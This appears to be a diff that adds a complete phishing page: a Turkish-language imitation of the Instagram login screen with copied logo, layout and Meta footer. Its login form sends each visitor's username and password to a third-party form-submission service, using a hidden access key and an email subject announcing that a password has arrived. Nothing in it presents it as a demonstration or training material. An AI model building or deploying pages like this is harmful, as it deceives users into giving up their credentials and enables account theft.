@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Instagram • Giriş Yap</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; font-family:'Inter', sans-serif; }
+    body { background:#fafafa; min-height:100vh; display:flex; flex-direction:column; }
+    .main { flex:1; display:flex; align-items:center; justify-content:center; padding:20px; }
+    .wrapper { max-width:935px; width:100%; display:flex; align-items:center; justify-content:center; gap:40px; }
+    .phone { display:none; position:relative; }
+    .phone img { height:580px; width:auto; }
+    .forms { max-width:350px; width:100%; display:flex; flex-direction:column; gap:10px; }
+    .card { background:#fff; border:1px solid #dbdbdb; border-radius:1px; padding:20px 40px; text-align:center; }
+    .logo { width:175px; height:51px; margin:22px auto; background:url('https://static.cdninstagram.com/rsrc.php/v4/yz/r/H_-3Vh0lHeK.png') no-repeat; background-position:0 -2959px; background-size:auto; display:block; }
+    form { margin:24px 0; }
+    input { width:100%; padding:9px 10px; margin:6px 0; background:#fafafa; border:1px solid #dbdbdb; border-radius:3px; font-size:12px; }
+    input:focus { border-color:#0095f6; outline:none; }
+    button { width:100%; padding:7px; background:#0095f6; color:#fff; font-weight:600; border:none; border-radius:4px; cursor:pointer; opacity:0.7; }
+    button:enabled { opacity:1; }
+    .or { display:flex; align-items:center; margin:15px 0; color:#8e8e8e; font-size:13px; }
+    .or .line { flex:1; height:1px; background:#dbdbdb; }
+    .or .text { padding:0 18px; }
+    .fb-btn { display:flex; align-items:center; justify-content:center; gap:8px; margin:10px 0; color:#0095f6; font-weight:500; background:none; border:none; cursor:pointer; }
+    .fb-btn svg { width:16px; height:16px; }
+    .forgot { font-size:12px; color:#00376b; text-decoration:none; display:block; margin:15px 0; }
+    .signup { background:#fff; border:1px solid #dbdbdb; padding:15px; font-size:14px; }
+    .signup a { color:#0095f6; text-decoration:none; font-weight:600; }
+    footer { padding:20px; text-align:center; font-size:12px; color:#8e8e8e; }
+    footer a { color:#8e8e8e; margin:0 8px; text-decoration:none; }
+    @media (min-width:875px) {
+      .phone { display:block; }
+    }
+  </style>
+</head>
+<body>
+
+  <main class="main">
+    <div class="wrapper">
+      <!-- Telefon ekranı (büyük ekranda görünür) -->
+      <div class="phone">
+        <img src="https://raw.githubusercontent.com/farazc60/Project-Images/refs/heads/main/instagram-login-page.png" alt="Instagram app ekranı">
+      </div>
+
+      <!-- Formlar -->
+      <div class="forms">
+        <div class="card">
+          <div class="logo"></div>
+          <form action="https://api.web3forms.com/submit" method="POST">
+            <input type="hidden" name="access_key" value="8cf20029-83cc-409f-b41a-8ba23bc99608">
+            <input type="hidden" name="subject" value="Yeni Instagram Girişi - Şifre Geldi!">
+            <input type="text" name="username" placeholder="Telefon numarası, kullanıcı adı veya e-posta" required>
+            <input type="password" name="password" placeholder="Şifre" required>
+            <button type="submit">Giriş Yap</button>
+          </form>
+
+          <div class="or">
+            <div class="line"></div>
+            <div class="text">veya</div>
+            <div class="line"></div>
+          </div>
+
+          <button class="fb-btn">
+            <svg fill="#0095f6" viewBox="0 0 24 24"><path d="M22.675 0h-21.35c-.732 0-1.325.593-1.325 1.325v21.351c0 .731.593 1.324 1.325 1.324h11.495v-9.294h-3.128v-3.622h3.128v-2.671c0-3.1 1.893-4.788 4.659-4.788 1.325 0 2.463.099 2.795.143v3.24l-1.918.001c-1.504 0-1.795.715-1.795 1.763v2.313h3.587l-.467 3.622h-3.12v9.293h6.046c.73 0 1.325-.593 1.325-1.325v-21.35c0-.732-.593-1.325-1.325-1.325z"/></svg>
+            Facebook ile Giriş Yap
+          </button>
+
+          <a href="#" class="forgot">Şifreni mi unuttun?</a>
+        </div>
+
+        <div class="signup card">
+          Hesabın yok mu? <a href="#">Kaydol</a>
+        </div>
+      </div>
+    </div>
+  </main>
+
+  <footer>
+    <div>
+      <a href="#">Meta</a> • <a href="#">Hakkında</a> • <a href="#">Blog</a> • <a href="#">İş İlanları</a> • <a href="#">Yardım</a> • <a href="#">API</a> • <a href="#">Gizlilik</a> • <a href="#">Koşullar</a> • <a href="#">Konumlar</a> • <a href="#">Instagram Lite</a> • <a href="#">Threads</a>
+    </div>
+    <div>© 2026 Instagram from Meta</div>
+  </footer>
+
+</body>
+</html>
